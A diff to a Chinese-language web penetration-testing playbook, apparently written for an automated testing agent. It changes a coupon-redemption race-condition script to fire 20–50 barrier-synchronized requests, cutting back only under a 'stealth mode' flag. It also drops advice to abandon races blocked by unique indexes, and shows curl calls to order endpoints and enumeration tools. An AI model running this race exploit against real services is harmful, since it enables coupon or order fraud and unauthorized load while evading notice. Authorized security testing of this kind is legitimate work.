@@ -155,22 +155,25 @@ curl -s -X POST "https://t/api/order/1001/confirm-receipt" -H "Authorization: Be
 curl -s -X POST "https://t/api/order/1001/cancel" -H "Authorization: Bearer $TOKEN" | head -c 400
 ```
 
-**竞态（2~5 并发，小规模）**
+**竞态（默认 20–50 并发同步屏障 / `web_test_race_condition`，仅 `ARTEX_STEALTH_MODE=on` 时缩为 2–5）**
 ```python
 # 竞态验证脚本（写到本意图工作目录）
-import concurrent.futures, requests, json, sys
+import concurrent.futures, os, requests, sys, threading
 URL = "https://t/api/coupon/redeem"
 TOK = sys.argv[1] if len(sys.argv) > 1 else ""
+WORKERS = 3 if os.getenv("ARTEX_STEALTH_MODE") == "on" else 30
 H = {"Authorization": f"Bearer {TOK}", "Content-Type": "application/json"}
+barrier = threading.Barrier(WORKERS)
 def hit(i):
+    barrier.wait(timeout=10)
     r = requests.post(URL, headers=H, json={"couponId": 9}, timeout=10)
     return i, r.status_code, r.text[:200]
-with concurrent.futures.ThreadPoolExecutor(max_workers=5) as ex:
-    for i, code, body in ex.map(hit, range(5)):
+with concurrent.futures.ThreadPoolExecutor(max_workers=WORKERS) as ex:
+    for i, code, body in ex.map(hit, range(WORKERS)):
         print(i, code, body)
 ```
-**看什么**：多个请求里**是否都返回 success**（= 无唯一性约束/无锁）。
-**先排除**：目标有唯一索引（DB 里看）或有幂等键 → 这种竞态多半不可利用，换方向。
+**看什么**：多个请求里**是否都返回 success**（或出现异常状态/重复副作用）。
+**不要提前放弃**：即使存在数据库唯一索引，也必须实测应用层竞态（先读后写 TOCTOU、缓存/分布式锁缺失、非原子状态流转、异步回调或空值窗口均可触发可利用竞态）。
 
 **TOCTOU**（检查后使用）：先查余额/权限，再执行，中间状态被改。
 
@@ -448,7 +451,7 @@ curl -s -D - -o /dev/null "https://t/api/news/1" | grep -iE "cache|age|etag"
 |---|---|
 | 拿基线流量 | `traffic_search`（必须指定 host）→ `traffic_get(id)` 看原文 |
 | 大响应 | `traffic_blob(hash)` 分段取 |
-| 并发脚本 | 写到**本意图工作目录**，用 `python3` 跑，2~5 并发 |
+| 并发脚本 | 优先调用 `web_test_race_condition`（HTTP/2 单包），或写到**本意图工作目录**用 `python3` 同步屏障跑 20–50 并发（`ARTEX_STEALTH_MODE=on` 时 2–5） |
 | 参数差异对照 | 两个响应存成文件后用 `diff_responses` 工具（结构化差分，自动滤噪声；不要用 `diff` 逐字节比——时间戳不同就报"不同"） |
 | 目录/参数枚举 | `ffuf` / `feroxbuster` / `gobuster` |
 | 端点枚举 | `katana`（爬路径） |
